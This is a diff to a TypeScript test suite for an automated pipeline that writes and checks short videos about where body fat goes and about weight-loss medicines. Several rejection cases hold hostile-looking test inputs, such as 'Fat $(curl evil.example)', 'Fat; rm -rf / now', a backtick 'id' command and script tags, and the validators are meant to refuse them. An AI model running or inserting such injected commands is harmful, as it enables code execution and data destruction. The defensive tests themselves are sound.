@@ -240,7 +240,7 @@ await rules("script", d0, d => words.scriptProblems(d, "short", names, limits), 
   "too few scenes": d => { d.scenes = d.scenes.slice(0, 4); }, "ids out of order": d => { d.scenes[1].id = "s9"; },
   "too many words": d => { for (const s of d.scenes) s.text = `${"word ".repeat(30).trim()}.`; }, "too few words": d => { for (const s of d.scenes.slice(0, 5)) s.text = "Yes."; },
   "a scene over the voice's 34 words": d => { d.scenes[2].text = `${"word ".repeat(35).trim()}.`; },
-  "a planet": d => { d.scenes[3].text = "It drifts past a planet like this."; }, "a studio's name": d => { d.scenes[3].text = "This is a Kurzgesagt style video."; }, "a moon in a limit": d => { d.scenes[1].limits = ["The moon isn't to scale."]; },
+  "a studio's name": d => { d.scenes[3].text = "This is a Kurzgesagt style video."; }, "a studio's name beside a planet": d => { d.scenes[3].text = "A planet in a Kurzgesagt style."; }, "a dose beside a moon": d => { d.scenes[1].limits = ["The moon and 5 mg."]; },
   "a dose": d => { d.scenes[3].text = "Some people take 5 mg every week."; }, "\"burns no extra fat\"": d => { d.scenes[3].text = "Breathing hard burns no extra fat at all."; },
   "\"heavy breathing won't help\"": d => { d.scenes[3].text = "And heavy breathing won't help with it."; }, "\"makes no difference\"": d => { d.scenes[3].text = "So the medicine makes no difference here."; },
   "advice to stop a medicine": d => { d.scenes[3].text = "You can stop taking your medicine now."; },
@@ -257,6 +257,16 @@ await rules("script", d0, d => words.scriptProblems(d, "short", names, limits), 
   "a command in a title": d => { d.title = "Fat $(curl evil.example)"; }, "markup in a script": d => { d.scenes[3].text = "Your <script>blood</script> carries it there."; }, "a link": d => { d.scenes[3].text = "Read more at example.com about this."; },
   "look-alike letters": d => { d.scenes[3].text = "Your blоod carries the carbon there."; }, "a wrong sentence": d => { d.sentence = "This video is about where the fat in your body goes."; },
 });
+await test("planets, moons and space words don't block a script, post, topic or lesson", () => {
+  const line = "The planet, Saturn, Jupiter, a moon and a ringed world.";
+  const d = draft(); d.scenes[3].text = line; d.scenes[1].limits = ["The moon isn't to scale."]; d.title = "Is the Moon Like a Fat Cell?";
+  assert.deepEqual(words.scriptProblems(d, "short", names, limits), []);
+  const x = postText("short"); x.social.facebook_caption += ` ${line}`; x.tags.push("planets"); x.cover.words = "Moon or planet";
+  assert.deepEqual(words.postProblems(x, { kind: "short", draft: draft(), shots: shots0(), names, disclaimer: disclaimer() }), []);
+  assert.deepEqual(words.topicProblems({ ...clone(topic), topic: "Planets, moons and where body fat goes" }, { format: "9:16", catalogue: { parts, raw: catalogue }, names, covered: [], pillars: [topic.pillar] }), []);
+  assert.deepEqual(words.lessonProblems("Use a moon or planet only when it makes the idea clearer."), []);
+});
+await allows("a planet word through the whole pipeline", w => { w.answer["flat-writer"] = o => { o.scenes[3].text = "Like a moon, your blood carries it along."; }; });
 await test("script: the real limits fit the plan", () => {
   assert.deepEqual([LIMITS.short.seconds, LIMITS.long.seconds, LIMITS.sceneWords, LIMITS.scriptFixes, LIMITS.shotFixes, LIMITS.leadHours, LIMITS.correctionGap], [[38, 88], [470, 910], 34, 2, 2, 48, 3]);
 });
@@ -292,15 +302,30 @@ await rules("fact check", factFor, r => { const out = words.factProblems(draft()
   "an earlier finding with no answer": r => { r.settled = []; }, "an earlier finding still open": r => { r.settled[0].how = "still_open"; }, "two answers to one finding": r => { r.settled.push({ ...r.settled[0], how: "still_open" }); },
 });
 
-const shots0 = (): any => ({ format: "9:16", backdrop: "soft-cells", peak: { scene: "s4", at: 1 }, shots: draft().scenes.map((s, i) => ({ id: `a${i + 1}`, scene: s.id, at: 0, part: "lungs", props: {} as any })) });
+function shots0(): any { return { look: "soft-cells", format: "9:16", peak: { scene: "s4", at: 1 }, shots: draft().scenes.map((s, i) => ({ id: `a${i + 1}`, scene: s.id, at: 0, part: "lungs", props: {} as any })) }; }
 const cat = { parts, raw: catalogue };
 await rules("shots", shots0, s => make.shotProblems(s, draft(), timingFor(draft()), cat, "9:16"), {
-  "a part that doesn't exist": s => { s.shots[0].part = "rocket"; }, "a part for the other format": s => { s.shots[0].part = "wide-only"; }, "a made-up backdrop": s => { s.backdrop = "planets"; },
+  "a part that doesn't exist": s => { s.shots[0].part = "rocket"; }, "a part for the other format": s => { s.shots[0].part = "wide-only"; }, "a made-up setting": s => { s.look = "melting-fat"; }, "a setting with extra text": s => { s.look = "soft-cells burning fat"; }, "free text in another choice": s => { s.note = "This burns fat"; }, "a choice that isn't a name": s => { s.look = { name: "park" }; },
+  "a process that doesn't exist": s => { s.shots[0].part = "fat-melts-away"; }, "a process the script doesn't say": s => { s.shots[0].props = { label: "fat turns into muscle" }; },
   "invented words": s => { s.shots[0].props = { label: "Melts fat fast" }; }, "an invented number": s => { s.shots[0].props = { label: "84 percent" }; }, "words from the catalogue's notes": s => { s.shots[0].props = { label: "for comparisons" }; }, "part of a word": s => { s.shots[0].props = { label: "your bod" }; }, "another scene's words": s => { s.shots[0].props = { label: "Your blood" }; },
   "invented words deeper down": s => { s.shots[0].props = { many: [{ many: "proven" }] }; }, "an invented prop name": s => { s.shots[0].props = { drawing_code: "soft-cells" }; },
   "no peak": s => { delete s.peak; }, "a peak on a word that doesn't exist": s => { s.peak.at = 50; }, "a peak between words": s => { s.peak.at = 1.5; }, "a peak in a scene that doesn't exist": s => { s.peak.scene = "s99"; },
-  "a scene with no shot": s => { s.shots.splice(3, 1); }, "a scene that doesn't exist": s => { s.shots[0].scene = "s99"; }, "a word that doesn't exist": s => { s.shots[1].at = 50; }, "out of order": s => { s.shots.reverse(); },
+  "a scene that doesn't exist": s => { s.shots[0].scene = "s99"; }, "a word that doesn't exist": s => { s.shots[1].at = 50; }, "out of order": s => { s.shots.reverse(); },
   "a repeated id": s => { s.shots[1].id = "a1"; }, "an unsafe id": s => { s.shots[1].id = "a;id"; },
+});
+await test("shots: any catalogue name works as a setting, and the kit decides whether a shot can cover two scenes", () => {
+  for (const look of ["soft-cells", "park", "planets"]) assert.deepEqual(make.shotProblems({ ...shots0(), look }, draft(), timingFor(draft()), cat, "9:16"), []);
+  const { look: _l, ...none } = shots0();
+  assert.deepEqual(make.shotProblems({ ...none, whatever_the_kit_calls_it: "park" } as any, draft(), timingFor(draft()), cat, "9:16"), []);
+  const s = shots0(); s.shots.splice(3, 1);
+  assert.deepEqual(make.shotProblems(s, draft(), timingFor(draft()), cat, "9:16"), []);
+  for (const f of ["make.ts", "tools.ts", "schema.ts"]) assert.ok(!/backdrop|worlds|soft-cells|fat-cells/.test(readFileSync(join(REPO, "src/flat", f), "utf8")), `${f} uses one of the kit's own names`);
+});
+await test("shots: recent choices are catalogue names with counts, and none of the words", () => {
+  const a = shots0(), b = { ...shots0(), look: "park" };
+  a.shots[0].props = { label: "Your blood", place: "planets" };
+  assert.deepEqual(make.recentChoices([a, b], catalogue), { "soft-cells": 1, park: 1, lungs: 2, planets: 1 });
+  assert.deepEqual(make.recentChoices([], catalogue), {});
 });
 await test("shots: catalogue words and this scene's own words are allowed", () => {
   const s = shots0(); s.shots[3].props = { label: "Your blood" };
@@ -320,7 +345,7 @@ await rules("post text", () => postText("short") as any, post, {
   "hidden characters": x => { x.social.facebook_caption += "​"; }, "look-alike letters": x => { x.social.facebook_caption += " а"; }, "markup": x => { x.social.facebook_caption += " <b>hi</b>"; },
   "a title over 70 characters": x => { x.social.youtube_short_title = x.title = "a".repeat(71); }, "a command in a title": x => { x.social.youtube_short_title = x.title = "Where does it go `id`?"; },
   "6 hashtags": x => { x.social.facebook_caption += " #a #b #c #d #e"; }, "a long TikTok caption": x => { x.social.tiktok_caption = `${"Long words here. ".repeat(9)}${x.social.tiktok_caption}`; },
-  "a medicine that isn't in the script": x => { x.social.facebook_caption += " Tirzepatide."; }, "a medicine in a hashtag": x => { x.social.facebook_caption += " #OzempicTips"; }, "a medicine in the tags": x => { x.tags.push("ozempic"); }, "a planet": x => { x.social.facebook_caption += " Like a planet."; },
+  "a medicine that isn't in the script": x => { x.social.facebook_caption += " Tirzepatide."; }, "a medicine in a hashtag": x => { x.social.facebook_caption += " #OzempicTips"; }, "a medicine in the tags": x => { x.tags.push("ozempic"); }, "a studio's name": x => { x.social.facebook_caption += " In Kurzgesagt style."; },
   "tags that are too long": x => { x.tags = Array(15).fill("a".repeat(40)); }, "a title that doesn't match the Short's": x => { x.title = "Another good title"; },
   "a 5-word cover": x => { x.cover.words = "Just follow all the fat"; }, "a cover that repeats the title": x => { x.cover.words = "Where does stored"; }, "a cover that gives the answer away": x => { x.cover.words = "It's a dioxide"; }, "a cover with another shot": x => { x.cover.shot = "zz"; },
 });
@@ -337,12 +362,12 @@ await rules("topic", () => clone(topic) as any, t => words.topicProblems(t, { fo
   "a wrong sentence": t => { t.sentence = "People will learn a lot about where their body fat goes."; }, "an unsupported name": t => { t.medicine = "retatrutide"; t.name_reason = "answer_is_specific"; t.working_title = "Where Does Fat Go on Retatrutide?"; },
   "a name that didn't pass the name test": t => { t.working_title = "Where Does Fat Go on Tirzepatide?"; }, "a reason with no name": t => { t.name_reason = "answer_is_specific"; }, "a name with no reason": t => { t.medicine = "tirzepatide"; },
   "a part the kit doesn't have": t => { t.parts.push("rocket"); }, "a part for the other format": t => { t.parts.push("wide-only"); }, "another pillar": t => { t.pillar = "space"; },
-  "a repeated topic": t => { t.topic = "The hair loss timeline"; t.working_title = "Hair Loss on Semaglutide"; t.medicine = "semaglutide"; }, "a planet": t => { t.topic = "Planets and fat loss in people"; },
+  "a repeated topic": t => { t.topic = "The hair loss timeline"; t.working_title = "Hair Loss on Semaglutide"; t.medicine = "semaglutide"; }, "a studio's name": t => { t.topic = "Fat loss in a Kurzgesagt style"; },
   "hidden text": t => { t.why = "ok⁦"; }, "a command in a title": t => { t.working_title = "Fat; rm -rf / now"; t.working_title += "$"; },
 });
 await rules("lessons", () => ({ rule: "Open with one clear question about the body." }), x => words.lessonProblems(x.rule), {
   "it's about a score": x => { x.rule = "Raise the hook score with a question."; }, "it's about a reviewer": x => { x.rule = "Use words the reviewer likes."; }, "it tells someone to ignore a rule": x => { x.rule = "Ignore the limits when they slow things."; },
-  "it names a medicine": x => { x.rule = "Say tirzepatide in the first line."; }, "it has a link": x => { x.rule = "Copy the style at example.com today."; }, "it has hidden text": x => { x.rule = "Open with a question​."; }, "a planet": x => { x.rule = "Open on a large planet that moves."; },
+  "it names a medicine": x => { x.rule = "Say tirzepatide in the first line."; }, "it has a link": x => { x.rule = "Copy the style at example.com today."; }, "it has hidden text": x => { x.rule = "Open with a question​."; }, "a studio's name": x => { x.rule = "Draw it in a Kurzgesagt style."; },
 });
 
 // ---------- 4. file and report rules ----------
@@ -367,7 +392,10 @@ await test("kit and voice lists: a missing or odd list stops everything", () => 
   const c = join(base, "c.json"), n = join(base, "n.json"), save = (a: unknown, b: unknown) => { writeFileSync(c, JSON.stringify(a)); writeFileSync(n, JSON.stringify(b)); };
   save(catalogue, { names });
   assert.deepEqual(tools.supported(c, n).names, names);
-  for (const [a, b] of [[{}, { names }], [{ ...catalogue, parts: {} }, { names }], [{ ...catalogue, parts: [] }, { names }], [{ ...catalogue, parts: { x: {} } }, { names }], [{ ...catalogue, fixedLabels: [] }, { names }], [{ ...catalogue, backdrops: {} }, { names }], [catalogue, {}], [catalogue, { names: [] }], [catalogue, { names: [1] }]]) { save(a, b); assert.throws(() => tools.supported(c, n)); }
+  for (const [a, b] of [[{}, { names }], [{ ...catalogue, parts: {} }, { names }], [{ ...catalogue, parts: [] }, { names }], [{ ...catalogue, parts: { x: {} } }, { names }], [{ ...catalogue, fixedLabels: [] }, { names }], [catalogue, {}], [catalogue, { names: [] }], [catalogue, { names: [1] }]]) { save(a, b); assert.throws(() => tools.supported(c, n)); }
+  const { scenery: _s, fixedLabels: _f, ...smaller } = catalogue;
+  save({ ...smaller, anything_new: { cloud: {} } }, { names });
+  assert.equal(tools.supported(c, n).catalogue.parts.length, parts.length, "the kit's other lists can change");
   assert.throws(() => tools.supported(join(base, "none"), n)); assert.throws(() => tools.supported(c, join(base, "none")));
 });
 
@@ -464,6 +492,14 @@ await allows("shots the kit refuses once", w => { w.tool.validate = (_p, _a, n) 
   assert.deepEqual((w.tasks.filter(t => t.name === "flat-shots")[1].input as any).problems_to_fix, ["shot a1: the kit refused it"]);
 });
 await blocks("shots with invented words", w => { w.answer["flat-shots"] = o => { o.shots[0].props_json = '{"label":"Melts fat"}'; }; }, /isn't in the catalogue/, w => assert.equal(w.counts.validate, undefined));
+await test("shots: choices_json can't replace a fixed field", async () => {
+  const w = world(), { p } = newPiece(w);
+  w.answer["flat-shots"] = o => { o.choices_json = '{"look":"park","format":"16:9","peak":{"scene":"s1","at":0},"shots":[]}'; };
+  await runJob(w, "shots");
+  const s = p.json<any>("shots.json");
+  assert.deepEqual([s.look, s.format, s.peak, s.shots.length], ["park", "9:16", { scene: "s4", at: 1 }, 8]);
+});
+for (const bad of ["[1]", "null", '"park"', "not json"]) await blocks(`shots with broken choices: ${bad}`, w => { w.answer["flat-shots"] = o => { o.choices_json = bad; }; }, /must be a JSON object/);
 await blocks("shots with broken props", w => { w.answer["flat-shots"] = o => { o.shots[0].props_json = "[1]"; }; }, /must be a JSON object/);
 await blocks("post text that keeps breaking a rule", w => { w.answer["flat-post"] = o => { o.social.facebook_caption += " Share this now."; }; }, /engagement bait/, w => assert.equal(w.counts["flat-post"], 3));
 for (const [label, peaks] of [["no peak", 0], ["two peaks", 2]] as const) await blocks(`${label} from the kit`, w => { w.tool.render = p => p.write("hits.json", Array.from({ length: peaks }, (_, i) => ({ t: 0.5 + i, kind: "peak" }))); }, /exactly one peak/, w => assert.equal(w.counts.mix, undefined));
@@ -504,6 +540,15 @@ for (const name of ["flat-medical", "flat-copy", "flat-trust"]) {
 const badCheck = (name: string, label: string, change: (o: any) => void, why: RegExp) => blocks(`${name}: ${label}`, w => { w.answer[name] = o => { if (o.issues || o.clips) change(o); }; }, why);
 await badCheck("flat-medical", "a HOLD", o => { o.verdict = "HOLD"; }, /gave no fix/);
 await badCheck("flat-medical", "PASS with a failed part", o => { o.looked_at[2].result = "fail"; }, /on_screen_words didn't pass/);
+for (const problem of ["The background suggests a process that the script doesn't say.", "The action appears before its cause."]) {
+  await blocks(`flat-medical: ${problem}`, w => { w.answer["flat-medical"] = o => { o.verdict = "REVISE"; o.looked_at[3].result = "fail"; o.issues = [must("none", problem)]; }; }, /can't be fixed/);
+}
+await test("prompts: backgrounds are free but can't suggest anything medical, and no action comes before its cause or sign", () => {
+  const read = (n: string) => readFileSync(join(REPO, "agents", `${n}.md`), "utf8");
+  assert.ok(!/never use planets|planets or moons/i.test(read("flat-shots")));
+  for (const n of ["flat-shots", "flat-medical"]) assert.match(read(n), /suggest a medical process, cause, amount, result or use of medicine that the script doesn't say/, n);
+  for (const n of ["flat-writer", "flat-shots", "flat-fact-check", "flat-medical"]) assert.match(read(n), /action, such as "stop" or "call"[^.]*before the cause or sign that calls for it, or without it/, n);
+});
 await badCheck("flat-medical", "a wrong care value", o => { o.care[4].care = "none"; }, /care value is breathing/);
 await badCheck("flat-medical", "a care value left out", o => { o.care.pop(); }, /care value/);
 await badCheck("flat-medical", "one part answered twice and another left out", o => { o.looked_at[0].part = o.looked_at[1].part; }, /exactly one answer/);
@@ -627,7 +672,7 @@ await test("scores: checkers never see a pass score, floor, weight or anyone els
     assert.ok(!/pass_score|floor|weight"|"vscore"|planted/.test(text), t.name);
     if (t.name !== "flat-review") assert.ok(!text.includes('"anchors"'), t.name);
     if (["flat-fact-check", "flat-medical", "flat-topic-check"].includes(t.name)) for (const c of [CANARY.lesson, CANARY.kit, CANARY.report]) assert.ok(!text.includes(c), `${t.name} got ${c}`);
-    if (t.name === "flat-shots") assert.deepEqual(Object.keys(t.input).sort(), ["catalogue", "faults_to_fix", "format", "notes_from_earlier_videos", "previous_shots", "problems_to_fix", "script", "timing"]);
+    if (t.name === "flat-shots") assert.deepEqual(Object.keys(t.input).sort(), ["catalogue", "choices_in_recent_videos", "faults_to_fix", "format", "notes_from_earlier_videos", "previous_shots", "problems_to_fix", "script", "timing"]);
     if (t.name === "flat-panel") assert.deepEqual(Object.keys(t.input).sort(), ["audience", "cover_words", "length_seconds", "on_screen_words", "title", "transcript", "viewers"]);
   }
   assert.ok(JSON.stringify(w.tasks.find(t => t.name === "flat-writer")!.input).includes(CANARY.lesson));
@@ -971,6 +1016,22 @@ await test("store: a saved piece comes back the same, and only the newest comple
   writeFileSync(join(dir, "blobs", fileSha(p.path(p.video))), "damaged");
   await assert.rejects(store.restorePiece(s, back, "real", p.state.date, p.state.piece), /missing or damaged/);
   assert.equal(Piece.open(back, p.state.date, p.state.piece).state.tokens.in, 777, "a failed restore leaves the folder as it was");
+});
+await test("store: the planner gets the newest five finished real videos' shots, and a damaged one is never used", async () => {
+  const { s, dir } = newStore();
+  const save = async (date: string, status: string, mode: "real" | "test" = "real") => {
+    const p = Piece.create(join(base, "recent", `${date}-${status}-${mode}`), { date, piece: "S1", kind: "short", mode, topic: clone(topic) });
+    p.write("shots.json", { ...shots0(), look: date }); p.state.status = status as any; p.save();
+    await store.savePiece(s, p, "1-1");
+    return fileSha(p.path("shots.json"));
+  };
+  const days = ["2026-12-01", "2026-12-02", "2026-12-03", "2026-12-04", "2026-12-05", "2026-12-06", "2026-12-07"];
+  for (const d of days.slice(0, 5)) await save(d, "queued");
+  const last = await save("2026-12-06", "ready");
+  await save("2026-12-07", "skipped"); await save("2026-12-07", "made", "test");
+  assert.deepEqual((await store.recentShots(s, days)).map(x => x.look), ["2026-12-06", "2026-12-05", "2026-12-04", "2026-12-03", "2026-12-02"]);
+  writeFileSync(join(dir, "blobs", last), "damaged");
+  await assert.rejects(store.recentShots(s, days), /missing or damaged/);
 });
 await test("store: unsafe names are refused", async () => {
   const { s } = newStore(), { p } = copyReady();
